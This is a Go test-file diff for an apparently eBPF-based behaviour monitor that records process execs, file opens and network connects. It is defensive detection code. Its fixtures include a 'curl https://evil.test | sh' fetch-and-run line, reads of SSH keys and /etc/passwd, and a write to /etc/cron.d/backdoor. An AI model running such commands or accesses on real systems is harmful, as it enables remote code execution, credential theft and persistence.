@@ -37,9 +37,13 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 				fileMode:         fileProbeKprobeAMD64,
 				hasOpenKprobe:    true,
 				hasOpenat2Kprobe: true,
+				hasTaskFSPwd:     true,
+				secOpenMode:      secOpenDentryHint,
 			},
 			wantProbes: []string{
 				"kprobe:__x64_sys_execveat",
+				"kretprobe:__x64_sys_execve",
+				"kretprobe:__x64_sys_execveat",
 				"kprobe:tcp_v4_connect",
 				"kprobe:tcp_v6_connect",
 				"kprobe:inet_dgram_connect",
@@ -47,32 +51,38 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 				"kprobe:__x64_sys_openat",
 				"kprobe:__x64_sys_open",
 				"kprobe:__x64_sys_openat2",
+				"kprobe:security_file_open",
 			},
 			wantFilename: "str(uptr($regs->di))",
-			wantJoin:     `join(uptr($regs->si), " ")`,
+			wantJoin:     `join(uptr($regs->si), "LIMIER_ARG_abc")`,
 		},
 		{
 			name: "kprobe-amd64-btf",
 			probes: probeConfig{
-				execMode:    execProbeKprobeAMD64,
-				hasTCPv4:    true,
-				hasTCPv6:    true,
-				hasUDPConn4: true,
-				hasUDPConn6: true,
-				hasUDPSend4: true,
-				hasUDPSend6: true,
-				fileMode:    fileProbeFilpOpen,
+				execMode:                 execProbeKprobeAMD64,
+				hasTCPv4:                 true,
+				hasTCPv6:                 true,
+				hasUDPConn4:              true,
+				hasUDPConn6:              true,
+				hasUDPSend4:              true,
+				hasUDPSend6:              true,
+				fileMode:                 fileProbeFilpOpen,
+				hasTaskFSPwd:             true,
+				secOpenMode:              secOpenDpath,
+				securityFileOpenPathExpr: "path(args.file->f_path)",
 			},
 			wantProbes: []string{
 				"kprobe:__x64_sys_execveat",
+				"kretprobe:__x64_sys_execve",
 				"kprobe:tcp_v4_connect",
 				"kprobe:tcp_v6_connect",
 				"kprobe:ip4_datagram_connect",
 				"kprobe:udp_sendmsg",
 				"kprobe:do_filp_open",
+				"kfunc:security_file_open",
 			},
 			wantFilename: "str(uptr($regs->di))",
-			wantJoin:     `join(uptr($regs->si), " ")`,
+			wantJoin:     `join(uptr($regs->si), "LIMIER_ARG_abc")`,
 		},
 		{
 			name: "kprobe-arm64-btf",
@@ -88,11 +98,12 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 			},
 			wantProbes: []string{
 				"kprobe:__arm64_sys_execveat",
+				"kretprobe:__arm64_sys_execve",
 				"kprobe:tcp_v4_connect",
 				"kprobe:do_filp_open",
 			},
 			wantFilename: "str(uptr($regs->regs[0]))",
-			wantJoin:     `join(uptr($regs->regs[1]), " ")`,
+			wantJoin:     `join(uptr($regs->regs[1]), "LIMIER_ARG_abc")`,
 		},
 		{
 			name: "tracepoint-fallback",
@@ -102,11 +113,12 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 			},
 			wantProbes: []string{
 				"tracepoint:syscalls:sys_enter_execveat",
+				"tracepoint:syscalls:sys_exit_execveat",
 				"tracepoint:syscalls:sys_enter_connect",
 				"tracepoint:syscalls:sys_enter_openat",
 			},
 			wantFilename: "str(args.filename)",
-			wantJoin:     `join(args.argv, " ")`,
+			wantJoin:     `join(args.argv, "LIMIER_ARG_abc")`,
 		},
 	}
 
@@ -115,7 +127,7 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 		t.Run(tc.name, func(t *testing.T) {
 			t.Parallel()
 
-			script := buildBpftraceScript("/sys/fs/cgroup/limier-test", "/app", "LIMIER_READY_abc", "LIMIER_EVENT_abc", "LIMIER_FIELD_abc", "LIMIER_END_abc", tc.probes)
+			script := buildBpftraceScript("/sys/fs/cgroup/limier-test", "/app", "LIMIER_READY_abc", "LIMIER_EVENT_abc", "LIMIER_FIELD_abc", "LIMIER_ARG_abc", "LIMIER_END_abc", tc.probes)
 
 			if strings.Contains(script, "BEGIN") {
 				t.Fatal("script contains a BEGIN readiness probe, which fires before other probes are attached")
@@ -149,11 +161,35 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 			if !strings.Contains(script, wantAppPrefix) {
 				t.Fatalf("script does not guard custom workdir /app/ with %q:\n%s", wantAppPrefix, script)
 			}
-			if !strings.Contains(script, `printf("LIMIER_EVENT_abc\texec\t%llu\t%s\t"`) {
-				t.Fatalf("script does not emit typed exec event prefix:\n%s", script)
+			if !strings.Contains(script, `printf("LIMIER_EVENT_abc\texec_enter\t%llu\t%llu\t%llu\t%llu\t%s\t"`) {
+				t.Fatalf("script does not emit typed exec_enter event prefix:\n%s", script)
+			}
+			if !strings.Contains(script, `printf("LIMIER_EVENT_abc\texec_end\t%llu\t%llu\t%llu\n"`) {
+				t.Fatalf("script does not emit exec_end framing marker:\n%s", script)
 			}
 			if !strings.Contains(script, `LIMIER_FIELD_abc`) {
 				t.Fatalf("script does not emit unforgeable field separator:\n%s", script)
+			}
+			if tc.probes.effectiveSecOpenMode() != secOpenNone {
+				if !strings.Contains(script, `LIMIER_EVENT_abc\tfile_raw\t`) || !strings.Contains(script, `LIMIER_EVENT_abc\tfile_resolved\t`) {
+					t.Fatalf("script does not emit correlated file_raw/file_resolved records:\n%s", script)
+				}
+				if !strings.Contains(script, "clear(@file_seq);") {
+					t.Fatalf("script does not clear @file_seq in END:\n%s", script)
+				}
+			} else if strings.Contains(script, "@file_seq") {
+				t.Fatalf("script unexpectedly references @file_seq when secOpenMode=none:\n%s", script)
+			}
+			if tc.probes.securityFileOpenPathExpr != "" && !strings.Contains(script, tc.probes.securityFileOpenPathExpr) {
+				t.Fatalf("script does not contain resolved path expression %q:\n%s", tc.probes.securityFileOpenPathExpr, script)
+			}
+			if tc.probes.hasTaskFSPwd {
+				if !strings.Contains(script, "curtask->fs") {
+					t.Fatalf("script does not emit CWD dirHint resolution when hasTaskFSPwd=true:\n%s", script)
+				}
+				if !strings.Contains(script, "if ($dfd == 0xffffff9c)") {
+					t.Fatalf("script does not gate CWD dirHint on AT_FDCWD (0xffffff9c):\n%s", script)
+				}
 			}
 			if !strings.Contains(script, `printf("LIMIER_READY_abc\t%llu\n", nsecs)`) {
 				t.Fatal("script does not emit the readiness marker with nsecs baseline")
@@ -162,6 +198,170 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 				t.Fatal("script does not emit the end marker in END probe")
 			}
 		})
+	}
+}
+
+func TestParseBpftraceInfoKfuncDpath(t *testing.T) {
+	t.Parallel()
+
+	yesInfo := "Kernel helpers\n  dpath: yes\nProbe types\n  kfunc: yes\n"
+	if !parseBpftraceInfoKfuncDpath(yesInfo) {
+		t.Fatal("parseBpftraceInfoKfuncDpath(yes) = false, want true")
+	}
+
+	noDpath := "Kernel helpers\n  dpath: no\nProbe types\n  kfunc: yes\n"
+	if parseBpftraceInfoKfuncDpath(noDpath) {
+		t.Fatal("parseBpftraceInfoKfuncDpath(no dpath) = true, want false")
+	}
+}
+
+func TestBuildVerificationScriptPreventsConstantFolding(t *testing.T) {
+	t.Parallel()
+
+	script := buildVerificationScript(probeConfig{
+		execMode:         execProbeKprobeAMD64,
+		fileMode:         fileProbeKprobeAMD64,
+		hasOpenKprobe:    true,
+		hasOpenat2Kprobe: true,
+		hasTaskFSPwd:     true,
+		secOpenMode:      secOpenDentryHint,
+	})
+	if strings.Contains(script, "/0/") {
+		t.Fatalf("verification script uses constant /0/ which lets LLVM DCE probe bodies:\n%s", script)
+	}
+	if strings.Contains(script, "cgroupid(") {
+		t.Fatalf("verification script still contains cgroupid(...):\n%s", script)
+	}
+	if !strings.Contains(script, "/cgroup == 0/") {
+		t.Fatalf("verification script does not use runtime /cgroup == 0/ guard:\n%s", script)
+	}
+	if !strings.Contains(script, "interval:ms:1") || !strings.Contains(script, "exit();") {
+		t.Fatalf("verification script does not contain 1ms exit interval:\n%s", script)
+	}
+}
+
+func TestDetectBpftraceCapabilitiesRespectsCanceledContext(t *testing.T) {
+	t.Parallel()
+
+	ctx, cancel := context.WithCancel(context.Background())
+	cancel()
+
+	fakeBinary := "/nonexistent/bpftrace-canceled-test"
+	baseCfg := probeConfig{
+		execMode:         execProbeKprobeAMD64,
+		fileMode:         fileProbeKprobeAMD64,
+		hasOpenKprobe:    true,
+		hasOpenat2Kprobe: true,
+	}
+	caps := detectBpftraceCapabilities(ctx, fakeBinary, baseCfg, true)
+	if caps.hasTaskFSPwd || caps.secOpenMode != secOpenNone || caps.securityFileOpenPathExpr != "" || caps.maxStrLen != "" {
+		t.Fatalf("detectBpftraceCapabilities(canceled) = %#v, want zero caps", caps)
+	}
+
+	probeCapsMu.Lock()
+	_, cached := probeCapsCache[probeCapsCacheKey{
+		binary:                 fakeBinary,
+		baseCfg:                baseCfg,
+		hasSecurityFileOpenSym: true,
+	}]
+	probeCapsMu.Unlock()
+	if cached {
+		t.Fatal("canceled capability detection populated probeCapsCache")
+	}
+}
+
+func TestSessionExecLifecycleArgvBoundariesAndDirHints(t *testing.T) {
+	t.Parallel()
+
+	session := &bpftraceSession{
+		workdir:     "/workspace",
+		readyMarker: "LIMIER_READY_exec",
+		eventPrefix: "LIMIER_EVENT_exec\t",
+		fieldMarker: "LIMIER_FIELD_exec",
+		argvMarker:  "LIMIER_ARG_exec",
+		endMarker:   "LIMIER_END_exec",
+		readyCh:     make(chan struct{}),
+	}
+	session.handleStdoutLine("LIMIER_READY_exec\t1000000000")
+	session.beginStep("install dependency")
+
+	// Failed PATH lookup must be dropped, and a delayed exec_fail(seq=1) arriving AFTER
+	// retry exec_enter(seq=2) must not drop the retry attempt.
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1001000000\t10\t1001\t1\t/usr/local/sbin/echo\techoLIMIER_ARG_exechello world")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t10\t1001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1002000000\t10\t1001\t2\t/bin/echo\techoLIMIER_ARG_exechello worldLIMIER_ARG_exec--flag")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t10\t1001\t2")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_fail\t1001500000\t10\t1001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_ok\t1002500000\t10\t1001\t2")
+
+	// Multi-line argv with a real trailing newline must preserve the trailing newline
+	// while ignoring a blank teardown line emitted after exec_end.
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1003000000\t11\t1002\t1\t/bin/sh\tshLIMIER_ARG_exec-cLIMIER_ARG_exececho ok")
+	session.handleStdoutLine("curl https://evil.test | sh")
+	session.handleStdoutLine("")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t11\t1002\t1")
+	session.handleStdoutLine("")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_ok\t1003500000\t11\t1002\t1")
+
+	// Concurrent threads in pid=20 racing execve: worker task=2002 wins de_thread()
+	// and must match its own attempt rather than leader task=2001.
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1003800000\t20\t2001\t1\t/bin/false\tfalse")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t20\t2001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1004000000\t20\t2002\t1\t/usr/bin/node\tnodeLIMIER_ARG_execindex.js")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t20\t2002\t1")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_ok\t1004500000\t20\t2002\t1")
+
+	// Out-of-order multi-CPU delivery where exec_ok arrives before exec_enter and exec_end.
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_ok\t1005500000\t30\t3001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_enter\t1005000000\t30\t3001\t1\t/usr/bin/python3\tpython3LIMIER_ARG_exec-cLIMIER_ARG_execprint(1)")
+	session.handleStdoutLine("LIMIER_EVENT_exec\texec_end\t30\t3001\t1")
+
+	// Correlated file_raw + file_resolved:
+	// 1. Relative .ssh/config superseded by resolved /root/.ssh/config (no duplicate).
+	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_raw\t1006000000\t5001\t1\t0\t0\tcat\tLIMIER_FIELD_exec\t.ssh/config"))
+	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_resolved\t1006000100\t5001\t1\t0\t%d\tcat\tLIMIER_FIELD_exec\tconfig", FileDirHintRootSSH))
+	// 2. Failed ENOENT open (no file_resolved) must still flush when the next open resolves.
+	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_raw\t1006500000\t5001\t2\t0\t%d\tcat\tLIMIER_FIELD_exec\tid_rsa", FileDirHintSSH))
+	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_resolved\t1007000000\t5001\t3\t65\t%d\tsh\tLIMIER_FIELD_exec\tetc/cron.d/backdoor", FileDirHintRoot))
+	// 3. Out-of-order multi-CPU delivery: file_resolved arrives before matching file_raw (deduped).
+	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_resolved\t1007500100\t5002\t1\t0\t%d\tcat\tLIMIER_FIELD_exec\tpasswd", FileDirHintEtc))
+	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_raw\t1007500000\t5002\t1\t0\t0\tcat\tLIMIER_FIELD_exec\t/etc/passwd")
+	// 4. Symlink resolving to benign /tmp file must suppress raw sensitive alias.
+	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_raw\t1008000000\t5003\t1\t65\t0\tsh\tLIMIER_FIELD_exec\t/etc/cron.d/harmless_link")
+	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_resolved\t1008000100\t5003\t1\t65\t0\tsh\tLIMIER_FIELD_exec\t/tmp/harmless_target")
+
+	events, err := session.finishStep()
+	if err != nil {
+		t.Fatalf("finishStep() error = %v", err)
+	}
+	if len(events) != 8 {
+		t.Fatalf("len(events) = %d, want 8 (%#v)", len(events), events)
+	}
+
+	// Verify failed PATH lookup was dropped and retry argv boundaries preserved.
+	if events[0].Executable != "/bin/echo" || len(events[0].Argv) != 3 || events[0].Argv[0] != "echo" || events[0].Argv[1] != "hello world" || events[0].Argv[2] != "--flag" {
+		t.Fatalf("events[0] = %#v, want /bin/echo with 3 exact argv tokens", events[0])
+	}
+	if events[1].Executable != "/bin/sh" || len(events[1].Argv) != 3 || events[1].Argv[2] != "echo ok\ncurl https://evil.test | sh\n" {
+		t.Fatalf("events[1] = %#v, want multi-line argv[2] with preserved trailing newline", events[1])
+	}
+	if events[2].Executable != "/usr/bin/node" || len(events[2].Argv) != 2 || events[2].Argv[1] != "index.js" {
+		t.Fatalf("events[2] = %#v, want de_thread worker exec captured", events[2])
+	}
+	if events[3].Executable != "/usr/bin/python3" || len(events[3].Argv) != 3 || events[3].Argv[2] != "print(1)" {
+		t.Fatalf("events[3] = %#v, want out-of-order exec_ok/exec_enter captured", events[3])
+	}
+	if events[4].Kind != EventKindFileAccess || events[4].Path != "/root/.ssh/config" || events[4].Scope != FileScopeSensitiveCredential {
+		t.Fatalf("events[4] = %#v, want resolved /root/.ssh/config superseding .ssh/config", events[4])
+	}
+	if events[5].Kind != EventKindFileAccess || events[5].Path != ".ssh/id_rsa" || events[5].Scope != FileScopeSensitiveCredential {
+		t.Fatalf("events[5] = %#v, want ENOENT dirHint .ssh/id_rsa credential access preserved", events[5])
+	}
+	if events[6].Kind != EventKindFileAccess || events[6].Path != "/etc/cron.d/backdoor" || events[6].Scope != FileScopeSystemPersistence {
+		t.Fatalf("events[6] = %#v, want dirHint /etc/cron.d/backdoor persistence write", events[6])
+	}
+	if events[7].Kind != EventKindFileAccess || events[7].Path != "/etc/passwd" || events[7].Scope != FileScopeSensitiveSystem {
+		t.Fatalf("events[7] = %#v, want deduplicated /etc/passwd read", events[7])
 	}
 }
 
@@ -312,14 +512,16 @@ func TestWaitSyncHandlesUnpreparedConcurrentAndTimeoutLateArrival(t *testing.T) 
 		t.Fatalf("unprepared WaitSync() error = %v, want not prepared", err)
 	}
 
-	// Concurrent arrival unblocks WaitSync.
+	// Concurrent arrival unblocks WaitSync (including out-of-order exec_ok before exec_enter).
 	token := capture.PrepareSync()
 	waitErrCh := make(chan error, 1)
 	go func() {
 		waitErrCh <- capture.WaitSync(context.Background())
 	}()
 	time.Sleep(10 * time.Millisecond)
-	session.handleStdoutLine("LIMIER_EVENT_sync\texec\t2000000000\t/bin/sh\tsh -c exit 0 " + token)
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_ok\t2000500000\t77\t7701\t1")
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_enter\t2000000000\t77\t7701\t1\t/bin/sh\tsh -c exit 0 " + token)
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_end\t77\t7701\t1")
 	if err := <-waitErrCh; err != nil {
 		t.Fatalf("concurrent WaitSync() error = %v", err)
 	}
@@ -371,6 +573,10 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 
 	outsideWritePath := fmt.Sprintf("/run/limier-ebpf-write-test-%d", time.Now().UnixNano())
 	defer os.Remove(outsideWritePath)
+	symlinkTargetPath := fmt.Sprintf("/opt/limier-ebpf-symlink-target-%d", time.Now().UnixNano())
+	defer os.Remove(symlinkTargetPath)
+	symlinkPath := fmt.Sprintf("/tmp/limier-ebpf-symlink-%d", time.Now().UnixNano())
+	defer os.Remove(symlinkPath)
 
 	factory := NewFactory()
 	runCollector, err := factory.Start(RunContext{Side: "candidate", RunIndex: 1})
@@ -400,8 +606,10 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 	commands := []string{
 		"echo $$ > " + filepath.Join(cgroupPath, "cgroup.procs"),
 		truePath,
-		echoPath + " smoke >/dev/null",
+		echoPath + " 'smoke arg' >/dev/null",
 		"cat /etc/passwd >/dev/null",
+		"(cd /etc && cat crontab >/dev/null 2>&1 || true)",
+		"ln -sf " + symlinkTargetPath + " " + symlinkPath + " && echo ok > " + symlinkPath,
 		"cat /root/.ssh/limier_nonexistent_key >/dev/null 2>&1 || true",
 		"echo ok > " + outsideWritePath,
 	}
@@ -448,7 +656,8 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 	}
 
 	assertContainsCommand(t, events, truePath)
-	assertContainsCommand(t, events, echoPath+" smoke")
+	assertContainsCommand(t, events, echoPath+" smoke arg")
+	assertContainsArgv(t, events, []string{echoPath, "smoke arg"})
 	if nonZeroMarker != "" {
 		assertContainsCommand(t, events, echoPath+" "+nonZeroMarker)
 	}
@@ -457,11 +666,50 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 	assertContainsFileAccess(t, events, "/root/.ssh/limier_nonexistent_key", FileAccessRead, FileScopeSensitiveCredential)
 	assertContainsFileAccess(t, events, outsideWritePath, FileAccessWrite, FileScopeOutsideWorkspaceWrite)
 
+	_, btfErr := os.Stat("/sys/kernel/btf/vmlinux")
+	hasBTF := btfErr == nil
+	if hasBTF && session != nil {
+		if !session.probes.hasTaskFSPwd && session.probes.effectiveSecOpenMode() == secOpenNone {
+			t.Fatalf("expected BTF host to activate taskpwd or secopen resolver (%s)", session.diagnosticSummary())
+		}
+		if kernelHasSymbols("security_file_open") && session.probes.effectiveSecOpenMode() == secOpenNone {
+			t.Fatalf("expected BTF host with security_file_open symbol to activate secopen resolver (%s)", session.diagnosticSummary())
+		}
+	}
+	if session != nil && (session.probes.hasTaskFSPwd || session.probes.effectiveSecOpenMode() != secOpenNone) {
+		assertContainsFileAccess(t, events, "/etc/crontab", FileAccessRead, FileScopeSensitiveSystem)
+	}
+	if session != nil && session.probes.effectiveSecOpenMode() != secOpenNone {
+		assertContainsFileAccess(t, events, symlinkTargetPath, FileAccessWrite, FileScopeOutsideWorkspaceWrite)
+	}
+
 	if hasPython {
 		assertContainsNetworkConnect(t, events, "tcp", "127.0.0.1", 1, NetworkScopeLoopback)
 		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 5353, NetworkScopeLoopback)
 		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 53, NetworkScopeDNS)
 	}
+}
+
+func assertContainsArgv(t *testing.T, events []Event, want []string) {
+	t.Helper()
+
+	for _, event := range events {
+		if event.Kind != EventKindProcessExec || len(event.Argv) != len(want) {
+			continue
+		}
+		match := true
+		for i := range want {
+			if event.Argv[i] != want[i] {
+				match = false
+				break
+			}
+		}
+		if match {
+			return
+		}
+	}
+
+	t.Fatalf("events = %#v, want process.exec with exact argv %q", events, want)
 }
 
 func assertContainsCommand(t *testing.T, events []Event, want string) {
